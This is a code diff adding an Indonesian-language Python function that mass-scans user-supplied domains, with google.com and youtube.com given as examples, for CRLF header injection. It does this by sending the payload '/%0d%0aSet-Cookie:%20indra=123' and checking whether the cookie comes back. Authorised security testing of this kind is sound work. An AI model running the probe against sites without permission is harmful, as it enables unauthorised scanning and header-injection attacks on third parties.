@@ -2092,3 +2092,30 @@ def cek_crlf():
             print("Hasil : AMAN, website tidak ketipu baris palsu")
     except Exception as e:
         print("Gagal:", e)
+
+def pemburu_crlf_banyak():
+    import socket, ssl
+    print("=== 166 PEMBURU CRLF BANYAK ===")
+    print("Contoh: google.com,youtube.com,wikipedia.org")
+    data = input("Domain pisah koma: ").strip()
+    domains = [d.strip().replace("https://","").replace("http://","").split("/")[0] for d in data.split(",") if d.strip()]
+    bahaya = 0
+    for domain in domains:
+        try:
+            ctx = ssl.create_default_context()
+            s = ctx.wrap_socket(socket.create_connection((domain,443),timeout=10), server_hostname=domain)
+            path = "/%0d%0aSet-Cookie:%20indra=123"
+            req = f"GET {path} HTTP/1.1\r\nHost: {domain}\r\nUser-Agent: Mozilla/5.0\r\nConnection: close\r\n\r\n"
+            s.sendall(req.encode())
+            balas = s.recv(8192).decode(errors="ignore")
+            s.close()
+            status = balas.splitlines()[0] if balas else "-"
+            kepala = balas.split("\r\n\r\n")[0].lower()
+            if "set-cookie: indra=123" in kepala:
+                hasil = "BAHAYA"; bahaya += 1
+            else:
+                hasil = "AMAN"
+            print(domain, "=>", hasil, "|", status)
+        except Exception as e:
+            print(domain, "=> GAGAL:", e)
+    print("Total dicek:", len(domains), "| BAHAYA:", bahaya)
